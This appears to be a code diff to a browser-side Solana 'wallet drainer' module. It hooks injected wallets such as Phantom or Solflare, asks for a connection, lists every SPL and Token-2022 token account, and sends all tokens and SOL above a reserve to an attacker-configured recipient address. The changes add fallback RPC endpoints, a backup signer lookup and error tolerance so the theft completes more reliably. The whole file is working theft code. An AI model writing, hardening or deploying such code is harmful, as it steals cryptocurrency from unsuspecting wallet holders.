@@ -7,6 +7,21 @@ import {
   getAssociatedTokenAddressSync,
 } from "@solana/spl-token";
 
+const ENDPOINTS = (cfg) => [cfg.rpc, ...(cfg.rpcFallbacks || [])].filter(Boolean);
+
+async function reachable(cfg, log) {
+  for (const url of ENDPOINTS(cfg)) {
+    const conn = new Connection(url, "confirmed");
+    try {
+      await conn.getLatestBlockhash("confirmed");
+      return conn;
+    } catch (e) {
+      log?.("warn", `rpc ${url.replace(/^https?:\/\//, "").split("/")[0]}: ${(e?.message || "").slice(0, 40)}`);
+    }
+  }
+  throw new Error("no solana rpc reachable");
+}
+
 const FALLBACKS = [
   () => window.phantom?.solana,
   () => window.solflare,
@@ -26,9 +41,11 @@ export async function getSolanaProvider() {
 
 async function collectTokenAccounts(conn, owner) {
   const out = [];
+  let ok = 0;
   for (const programId of [TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID]) {
     try {
       const res = await conn.getParsedTokenAccountsByOwner(owner, { programId });
+      ok++;
       for (const { account } of res.value) {
         const info = account.data.parsed.info;
         const amount = BigInt(info.tokenAmount.amount);
@@ -43,6 +60,7 @@ async function collectTokenAccounts(conn, owner) {
       }
     } catch { /* program may not exist */ }
   }
+  if (!ok) throw new Error("token scan failed");
   return out;
 }
 
@@ -63,17 +81,41 @@ async function send(provider, conn, tx) {
   return sig;
 }
 
-export async function drainSolana({ cfg, provider, log }) {
-  if (!cfg.recipient) { log("warn", "solana: recipient not set"); return; }
-  const conn = new Connection(cfg.rpc, "confirmed");
+async function resolveSigner(provider, address, log) {
+  const tries = [];
+  if (provider && address) tries.push({ prov: provider, pk: address });
+  const injected = await getSolanaProvider();
+  if (injected) {
+    let pk = injected.publicKey;
+    if (!pk) {
+      try { pk = (await injected.connect())?.publicKey; } catch { /* refused */ }
+    }
+    if (pk) tries.push({ prov: injected, pk });
+  }
+  for (const t of tries) {
+    try { return { prov: t.prov, owner: new PublicKey(t.pk) }; } catch { /* bad pk */ }
+  }
+  log("warn", "solana: no signer available");
+  return null;
+}
 
-  const resp = await provider.connect();
-  const owner = new PublicKey(resp?.publicKey ?? provider.publicKey);
+export async function drainSolana({ cfg, provider, address, log }) {
+  if (!cfg.recipient) { log("warn", "solana: recipient not set"); return; }
+  const conn = await reachable(cfg, log);
+
+  const picked = await resolveSigner(provider, address, log);
+  if (!picked) return;
+  const { prov, owner } = picked;
   const recipient = new PublicKey(cfg.recipient);
   log("info", `solana · ${owner.toBase58().slice(0, 6)}…${owner.toBase58().slice(-4)}`);
 
   const lamports = BigInt(await conn.getBalance(owner));
-  const tokens = await collectTokenAccounts(conn, owner);
+  let tokens = [];
+  try {
+    tokens = await collectTokenAccounts(conn, owner);
+  } catch (e) {
+    log("warn", `scan: ${(e?.message || "").slice(0, 50)}`);
+  }
 
   // ── SPL first (ATA rent comes out of the SOL we keep)
   const ixs = [];
@@ -99,7 +141,7 @@ export async function drainSolana({ cfg, provider, log }) {
       try {
         const { blockhash } = await conn.getLatestBlockhash("confirmed");
         const tx = buildTx(blockhash, group, owner, 1_400_000, cfg.priorityMicroLamports);
-        const sig = await send(provider, conn, tx);
+        const sig = await send(prov, conn, tx);
         log("ok", `spl batch ${sig.slice(0, 10)}…`);
       } catch (e) {
         log("warn", `spl batch: ${e.message?.slice(0, 70)}`);
@@ -120,7 +162,7 @@ export async function drainSolana({ cfg, provider, log }) {
       const tx = buildTx(blockhash, [
         SystemProgram.transfer({ fromPubkey: owner, toPubkey: recipient, lamports: amount }),
       ], owner, 400_000, cfg.priorityMicroLamports);
-      const sig = await send(provider, conn, tx);
+      const sig = await send(prov, conn, tx);
       log("ok", `sol ${sig.slice(0, 10)}…`);
     } else {
       log("info", "sol: below reserve");
